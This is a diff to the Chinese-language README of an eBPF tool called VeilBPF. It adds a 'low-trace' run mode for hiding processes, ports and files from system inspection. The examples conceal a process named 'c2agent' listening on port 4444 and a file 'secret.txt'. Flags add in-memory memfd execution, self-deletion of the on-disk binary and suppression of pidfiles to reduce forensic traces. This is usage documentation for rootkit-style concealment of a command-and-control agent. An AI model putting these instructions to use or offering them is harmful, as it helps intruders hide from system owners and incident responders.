@@ -1,4 +1,4 @@
-# VeilBPF 1.0.0
+# VeilBPF 1.1.0
 
 [![ci](https://github.com/12T4/veilbpf/actions/workflows/ci.yml/badge.svg)](https://github.com/12T4/veilbpf/actions/workflows/ci.yml)
 [![license: GPL-2.0 + NO CLAUDE](https://img.shields.io/badge/license-GPL--2.0%20%2B%20NO%20CLAUDE-blue.svg)](NO_CLAUDE.md)
@@ -130,6 +130,49 @@ pin = yes
 - `hide_port` 同时匹配本地端口和远端端口（监听行与已建立连接行都会隐藏），端口以十六进制大写 4 位在 `/proc/net/*` 文本中匹配，以网络字节序在 sock_diag 中匹配；TCP/UDP、IPv4/IPv6 通用。
 - 文件名隐藏为整串 basename 精确匹配（48 字节内，`h = h*131 + c`，首字节 0 截断；`compat` 构建限制 16 字节）。
 
+### 低痕迹参数化模式（`veilbpf run`，v1.1+）
+
+不需要写配置文件、不需要 `install`、不修改 systemd/grub，所有目标直接用参数给出：
+
+```bash
+# 最常用：后台运行，隐藏进程名、端口、文件名
+./veilbpf run --comm c2agent --port 4444 --name secret.txt --background
+
+# 前台调试（可见实时日志；停止：Ctrl-C 或 kill -TERM）
+./veilbpf run --comm c2agent --port 4444 -v
+
+# 低痕迹加强：memfd 内存态执行 + 启动成功后删除磁盘二进制 + 不写 pidfile
+cp veilbpf /dev/shm/veilbpf
+/dev/shm/veilbpf run --comm c2agent --port 4444 --name secret.txt \
+    --ephemeral --self-delete --no-pidfile --background
+```
+
+参数说明：
+
+| 参数 | 作用 |
+|------|------|
+| `--comm NAME[,NAME...]` | 按进程 comm 隐藏（最长 15 字符，可重复/逗号分隔） |
+| `--pid PID[,PID...]` | 按 PID 隐藏 |
+| `--name FILE[,FILE...]` | 按 basename 隐藏文件 |
+| `--port PORT[,PORT...]` | 隐藏 TCP/UDP 端口（`/proc/net/*` 与 `ss`） |
+| `--children` / `--no-children` | 是否隐藏子孙进程（默认开） |
+| `--hide-self` / `--no-hide-self` | 是否隐藏 daemon 自身（默认开） |
+| `--pin` / `--no-pin` | 是否 pin 到 bpffs 以支持崩溃保持（**run 模式默认关**；需要崩溃保持时显式加 `--pin`） |
+| `--no-lsm` | 不加载 BPF LSM 伴随程序 |
+| `--force-legacy` | 强制 `compat` 变体（4.17–5.9） |
+| `-d`, `--background` | fork 到后台，启动成功后打印 PID |
+| `--ephemeral` | 把自身复制到 `memfd` 后用 `execveat` 执行，运行进程不再依赖磁盘上的 exe 文件 |
+| `--self-delete` | 隐藏生效后 `unlink` 磁盘上的原二进制（不可恢复，慎用） |
+| `--pidfile PATH` | 自定义 pidfile（默认 `/run/veilbpf.pid`） |
+| `--no-pidfile` | 不写 pidfile；启动输出会打印 PID，停止用 `kill -TERM <pid>` |
+| `-q`, `--quiet` | 静默启动摘要 |
+| `-v`, `--verbose` | 打印加载诊断 |
+
+低痕迹模式默认避免：配置文件、systemd unit、grub 修改、日志文件、bpffs pin、安装到 `/usr/local/sbin`。
+注意：`--ephemeral` 进程的 `/proc/<pid>/exe` 仍会显示 `/memfd:veilbpf (deleted)`（root 可见），
+`bpftool prog/link/map show` 仍可枚举 BPF 对象；`--pin`、`--pidfile`、`--self-delete` 也会产生对应的
+bpffs/pidfile/删除痕迹。低痕迹是减少常规盘点痕迹，而不是无痕 anti-forensics。
+
 ### 崩溃保持与清理
 
 - `pin = yes` 时，所有 attach 的 link、tail-call 用的 `progs` map 与统计 map 都 pin 在 `/sys/fs/bpf/veilbpf/`（`progs` 必须 pin：内核会在 map 最后一个用户态引用消失时清空 prog_array，导致 tail-call 循环程序被卸载；实测验证过该坑）。
@@ -215,9 +258,10 @@ veilbpf/
 
 ```bash
 veilbpf doctor [-v]                     # 内核能力自检
+veilbpf run [options]                   # 低痕迹参数化模式（推荐，见 run --help）
 veilbpf daemon [-c FILE] [--force-legacy] [--no-lsm] [--no-pin] [-v]
-veilbpf status [-c FILE]                # daemon 状态/配置/计数器
-veilbpf stop                            # 停止并清除隐藏
+veilbpf status [-c FILE] [--pidfile FILE]  # daemon 状态/配置/计数器
+veilbpf stop [--pidfile FILE]           # 停止并清除隐藏
 veilbpf install [--config FILE]         # 安装 systemd 服务并启动
 veilbpf uninstall [--purge] [--restore-grub]
 veilbpf lsm-enable | lsm-disable        # grub 启动参数添加/恢复 bpf LSM
